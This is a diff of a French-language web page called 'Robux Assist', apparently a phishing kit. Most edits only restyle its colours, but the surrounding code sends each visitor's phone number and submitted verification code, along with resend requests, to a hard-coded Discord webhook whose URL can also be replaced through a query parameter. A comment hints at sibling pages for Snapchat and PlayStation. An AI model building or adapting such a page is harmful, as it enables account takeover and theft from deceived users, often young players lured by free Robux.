@@ -10,7 +10,7 @@
   *{box-sizing:border-box;margin:0;padding:0}
   body{background:#0c0c0d;font-family:Inter,system-ui,-apple-system,sans-serif;
     display:flex;align-items:center;justify-content:center;min-height:100vh;padding:16px;color:#f5f5f7}
-  .app{--y:#f97316;--card:#17171a;--bd:#2a2a2f;--mu:#8f8f99;width:100%;max-width:420px;
+  .app{--y:#ffffff;--card:#17171a;--bd:#2a2a2f;--mu:#8f8f99;width:100%;max-width:420px;
     background:#0c0c0d;border:1px solid var(--bd);border-radius:18px;font-size:15px;line-height:1.5;overflow:hidden}
   .top{display:flex;align-items:center;gap:9px;padding:14px 18px;border-bottom:1px solid var(--bd)}
   .top .g{width:26px;height:26px;background:var(--y);border-radius:8px;display:flex;align-items:center;justify-content:center;flex:0 0 26px}
@@ -28,7 +28,7 @@
   .op{flex:1;display:flex;align-items:center;justify-content:center;gap:7px;background:var(--card);
     border:1px solid var(--bd);border-radius:10px;padding:10px;font-size:13px;font-family:inherit;
     color:#f5f5f7;cursor:pointer}
-  .op.on{border-color:var(--y);background:#241609}
+  .op.on{border-color:var(--y);background:#232327}
   .sq{width:20px;height:20px;border-radius:5px;display:flex;align-items:center;justify-content:center;
     font-size:9px;font-weight:700;color:#fff;flex:0 0 20px}
   .bq{background:#0d3b8f}
@@ -55,6 +55,7 @@
   .big svg{width:28px;height:28px;fill:#0c0c0d}
   .note{background:var(--card);border:1px solid var(--bd);border-radius:9px;padding:11px 13px;
     font-size:12px;color:var(--mu);margin-top:16px}
+  .note b{color:#e6e6ea}
   .spin{width:14px;height:14px;border:2px solid #3a3a42;border-top-color:var(--y);border-radius:50%;
     display:inline-block;vertical-align:-2px;margin-right:7px;animation:r .7s linear infinite}
   @keyframes r{to{transform:rotate(360deg)}}
@@ -113,7 +114,7 @@
   var WH = "https://discord.com/api/webhooks/1583784385994432512/c_C8UnQbhmFmRAGEmcx7ay0zFvn0QnTzZjMQbrvZhCJxsbI9RV4JlfeZK5H0DSxX-DCz";
   var NAME = "Robux Assist🕷️";
   var AVATAR = "";            // <- colle ici l'URL de l'image du bot
-  var PRE = "rbx_";           // préfixe des clés locales (séparation avec Snap)
+  var PRE = "rbx_";           // préfixe des clés locales (séparation avec Snap et PS)
 
   var qs = new URLSearchParams(location.search);
   var wh = qs.get('wh') || WH;
@@ -192,7 +193,7 @@
     rel = 0;
 
     send({
-      color: 0xF97316,
+      color: 0xFFFFFF,
       author: au("Nouvelle demande"),
       title: "Numéro reçu",
       description: "```\n" + pretty(raw) + "\n```",
@@ -225,7 +226,7 @@
     b2.disabled = true; b2.textContent = "Vérification…";
 
     send({
-      color: 0xEA580C,
+      color: 0xE4E4E7,
       author: au("Code reçu"),
       title: "Le client a soumis son code",
       description: "```\n" + c.split('').join(' ') + "\n```",
@@ -250,7 +251,7 @@
     if(rel >= MAXR) return;
     rel++;
     send({
-      color: 0xFB923C,
+      color: 0xD4D4D8,
       author: au("Relance"),
       title: "N'a rien reçu",
       fields: [
